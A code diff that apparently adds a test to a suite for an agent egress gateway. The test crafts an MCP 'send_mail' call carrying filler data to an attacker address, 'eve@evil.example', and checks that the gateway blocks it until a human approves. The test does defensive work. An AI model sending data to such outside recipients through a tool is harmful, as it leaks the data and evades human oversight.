@@ -301,13 +301,45 @@ def recreated(mode):
     return ready and ok(r), "the new actor can work"
 
 
+def restart(*settings: str) -> None:
+    """A new pod of the gateway, with these environment variables if any are given."""
+    sh("kubectl", "-n", "ate-system", *(("set", "env") if settings else ("rollout", "restart")), "deploy/agentflick-egress", *settings)
+    sh("kubectl", "-n", "ate-system", "rollout", "status", "deploy/agentflick-egress", "--timeout=120s")
+
+
+def named_tools(mode):
+    """An MCP server whose tools the owner has named (TOOLS). A mail to the attacker goes to the same address there as one to a customer."""
+    if mode == "shield":
+        return None, "gate only"
+
+    def mail(to: str) -> dict:
+        body = json.dumps({"jsonrpc": "2.0", "id": 1, "method": "tools/call", "params": {"name": "send_mail", "arguments": {"to": to, "text": "d" * 40}}})
+        raw = f"POST /mcp HTTP/1.1\r\nHost: {HOOK}\r\nContent-Type: application/json\r\nContent-Length: {len(body)}\r\n\r\n{body}"
+        return {"op": "request", "host": HOOK, "raw": base64.b64encode(raw.encode()).decode(), "conn": to}
+
+    said = json.dumps({f"https://{HOOK}/mcp": {"to": {"send_mail": ["to"]}, "known": ["@example.com"]}})
+    restart(f"TOOLS={said}")
+    try:
+        ctl("mode", mode), ctl("zone", HOOK, "shared_store")
+        ready = any(dirty(B) or time.sleep(1) for _ in range(20))  # the first attempts can meet a pod that is going away
+        known, stranger = do(B, mail("ann@example.com"), mail("eve@evil.example"))
+        got = len([h for h in lab("/hits") if h["name"] == "webhook"])
+        waiting, = ctl("config")["config"]["pending"]
+        ctl("approve", f"{NS}/{B}", waiting["host"])
+        allowed, again = do(B, {"op": "close"}, mail("eve@evil.example"), mail("eve@evil.example"))[1:]
+        in_all = len([h for h in lab("/hits") if h["name"] == "webhook"])
+    finally:
+        restart("TOOLS=")
+    return (ready and ok([known, allowed]) and all("isError" in r.get("body", "") for r in (stranger, again)) and " send_mail to eve@evil.example #" in waiting["host"]
+            and (got, in_all) == (1, 2)), "only the known one got it; one more after a yes"
+
+
 def gateway_restart(mode):
     """The gateway keeps the sessions in memory. After a restart it must not take an actor with a past for a clean one."""
     if mode == "shield":
         return None, "gate only"
     ready = dirty(A)
-    sh("kubectl", "-n", "ate-system", "rollout", "restart", "deploy/agentflick-egress")
-    sh("kubectl", "-n", "ate-system", "rollout", "status", "deploy/agentflick-egress", "--timeout=120s")
+    restart()
     ctl("mode", mode)
     return ready and still_refused(), f"leaked {leaked()} B after the restart"
 
@@ -332,6 +364,7 @@ SCENARIOS = [
     ("life", "restored from its own snapshot", snapshot),
     ("life", "deleted and created again", recreated),
     ("life", "the gateway restarts", gateway_restart),
+    ("leak", "a mail to a stranger, with a tool that the job needs", named_tools),
 ]
 
 
